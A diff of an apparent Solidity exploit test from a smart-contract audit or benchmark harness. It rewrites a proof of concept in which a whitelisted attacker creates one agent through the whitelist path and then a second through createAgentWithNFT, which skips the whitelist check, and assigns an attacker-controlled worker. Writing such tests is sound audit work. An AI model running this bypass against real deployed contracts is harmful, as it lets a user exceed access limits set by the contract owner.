@@ -1,66 +1,54 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L12_r1 is ExhibitHarness {
-    address attacker;
-    MockERC721 nft;
-
-    function _setupState() private {
-        attacker = makeAddr("attacker");
-        _attacker(attacker);
-        _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1); // owner calls resetAgentCreationStatus
-
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(attacker, 1);
-        nft.mint(attacker, 2);
-        nft.mint(attacker, 3);
-
-        // owner promotes attacker to whitelist user (normal setup)
-        blueprint.addWhitelistAddress(attacker);
-    }
-
-    function _whitelistCreate(bytes32 pid, uint256 tokenId) private returns (bytes32 rid) {
-        vm.prank(attacker);
-        rid = blueprint.createAgentWithWhitelistUsers(pid, "prop", dummyAddress, "https://crestal", tokenId);
-    }
+    address internal attacker;
+    address internal worker;
+    MockERC721 internal nft;
 
     function exploit() internal override {
-        _setupState();
+        _impact("token_decimals", 18);
 
-        // 1) attacker consumes the whitelist slot (agent #1)
-        bytes32 rid1 = _whitelistCreate(bytes32("proj1"), 1);
-        assertTrue(rid1 != 0, "first whitelist agent failed");
-        assertEq(uint256(blueprint.whitelistUsers(attacker)), 2, "status should be Pickup"); // 2 = Pickup
+        attacker = vm.addr(0xA11CE);
+        worker = address(0xBEEF);
+        nft = new MockERC721();
 
-        // 2) owner resets creation status (admin action)
-        blueprint.resetAgentCreationStatus(attacker, 1);
-        assertEq(uint256(blueprint.whitelistUsers(attacker)), 1, "status should be Issued after reset"); // 1 = Issued
+        // Admin setup: configure NFT contract, whitelist attacker, mint NFTs.
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(attacker);
+        nft.mint(attacker, 1);
+        nft.mint(attacker, 2);
 
-        // 3) attacker creates agent #2 via the NFT path, which performs no whitelist
-        //    status check and never marks the whitelist slot as consumed
-        bytes memory data = abi.encodeCall(
-            BlueprintCore.createAgentWithNFT,
-            (bytes32("proj2"), "prop", dummyAddress, "https://crestal", 2)
-        );
-        bool ok = _bypass("nftPathSkipsWhitelistSlot", address(blueprint), data);
-        assertTrue(ok, "createAgentWithNFT failed");
-
-        // harmful outcome: whitelist slot still unconsumed after NFT-path creation
-        assertEq(
-            uint256(blueprint.whitelistUsers(attacker)),
-            1,
-            "NFT path consumed whitelist slot unexpectedly"
+        // First agent creation through the whitelist path.
+        vm.prank(attacker);
+        blueprint.createAgentWithWhitelistUsers(
+            keccak256("project-1"),
+            "base64Proposal1",
+            address(0),
+            "serverURL1",
+            1
         );
 
-        // 4) attacker can therefore create yet another agent via the whitelist path (agent #3)
-        bytes32 rid3 = _whitelistCreate(bytes32("proj3"), 3);
-        assertTrue(rid3 != 0, "extra whitelist agent blocked: no bypass");
-        assertTrue(
-            blueprint.getLatestDeploymentRequestID(attacker) != 0, "attacker has multiple deployment requests"
+        // Bypass: whitelisted user creates another agent via createAgentWithNFT,
+        // assigning an attacker-controlled worker.
+        bytes32 project2 = keccak256("project-2");
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            project2,
+            "base64Proposal2",
+            worker,
+            "serverURL2",
+            2
         );
+
+        vm.prank(attacker);
+        bool ok = _bypass("whitelistedUserCreatesSecondAgentViaNFT", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
+
+        assertEq(blueprint.getLatestUserProjectID(attacker), project2, "second project not created");
+        assertEq(uint256(blueprint.nftTokenIdMap(2)), 2, "second NFT not marked used");
     }
 }
